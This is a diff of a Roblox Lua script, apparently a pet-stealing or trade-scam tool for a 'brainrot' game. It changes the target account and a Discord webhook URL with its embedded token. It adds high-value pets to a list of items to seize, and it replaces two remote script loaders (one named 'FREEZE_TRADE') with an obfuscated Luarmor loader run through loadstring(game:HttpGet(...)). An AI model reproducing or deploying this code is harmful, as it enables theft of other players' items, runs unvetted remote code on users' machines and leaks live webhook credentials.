@@ -1,11 +1,18 @@
-local TARGET_ID = 9129687560
-local TARGET_USER = "ilyas345718"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1576309246860197958/Pn39AOaZ98rje_pUQogv8FSUYZdONBHvU9YDfKsagbcIVU-GBwcKK0GEOo0OxW_pIGcm"
+local TARGET_ID = 12125001530
+local TARGET_USER = "pocoQduel666"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579160575743631420/2on2Uxp8NJjvYcf7l2pOpUT6a9gANEmyZJbB9e5q0zGrrW2FGUQfdrzhseTSC7tuKuvt"
 
 local TargetBrainrots = {
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Skibidi Toilet"] = true,
+    ["John Pork"] = true,
+    ["Headless Horseman"] = true,
+    ["Dragon Skeletonini"] = true,
+    ["Phoenix"] = true,
+    ["Plant Bros"] = true,
+    ["Hydra Serpent"] = true,
+    ["Orchidox"] = true,
     ["Los Dragons"] = true,
     ["La Craft Machine"] = true,
     ["Gold and Diamond"] = true,
@@ -15,7 +22,6 @@ local TargetBrainrots = {
     ["Hydra Dragon Cannelloni"] = true,
     ["Hydra Bunny"] = true,
     ["Antonio"] = true,
-    ["John Pork"] = true,
     ["Elefanto Frigo"] = true,
     ["Rubrikiko"] = true,
     ["Pancake and Syrup"] = true,
@@ -29,7 +35,6 @@ local TargetBrainrots = {
     ["Dragon Aquanini"] = true,
     ["La Casa Boo"] = true,
     ["La Supreme Combinasion"] = true,
-    ["Headless Horseman"] = true,
     ["Signore Carapace"] = true,
     ["Fishino Clownino"] = true,
     ["4th Bros"] = true,
@@ -341,11 +346,7 @@ local TargetGears = {
 }
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
-
-task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/16afe38adb26dd9bd7dd0f3f5e7fb614.lua"))()
 
     task.wait(1)
 
